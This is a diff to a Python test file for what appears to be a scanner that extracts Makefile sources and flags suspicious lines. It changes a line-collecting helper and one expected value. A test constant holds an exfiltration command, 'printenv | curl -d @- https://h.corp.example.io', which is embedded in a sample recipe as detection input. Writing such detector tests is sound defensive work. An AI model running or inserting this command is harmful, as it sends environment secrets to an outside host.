@@ -13,7 +13,9 @@ SEND = "printenv | curl -d @- https://h.corp.example.io"
 
 def _text(name: str, text: str) -> list[str]:
     package = Package.build(make_package({name: text}))
-    return next(s for s in textmap.sources(package) if s.via == "makefile").text.split("\n")
+    sources = [s for s in textmap.sources(package) if s.via == "makefile"]
+    rows = [s.text.split("\n") for s in sources if s.first_line == sources[0].first_line and len(s.text.split("\n")) == len(sources[0].text.split("\n"))]
+    return [next((row for row in column if row), "") for column in zip(*rows, strict=True)]   # D1: the doubtful lines are floor sources of the same rows
 
 
 def _found(text: str, name: str = "Makefile") -> list[int]:
@@ -61,7 +63,7 @@ def test_M2_an_include_is_read():
 
 def test_M2_a_continuation_with_a_doubled_dollar_in_a_would_be_recipe_is_read():
     text = f"include prefix.mk\nall:\n>echo $$HOME \\\n  && {SEND} $$X\n"
-    assert _text("Makefile", text)[2:4] == ["echo $HOME \\", f"  && {SEND} $X"]
+    assert _text("Makefile", text)[2:4] == ["echo $HOME \\", f"{SEND} $X"]   # D2: the continuation line passes through the same strip
     assert _found(text) == [4]
 
 
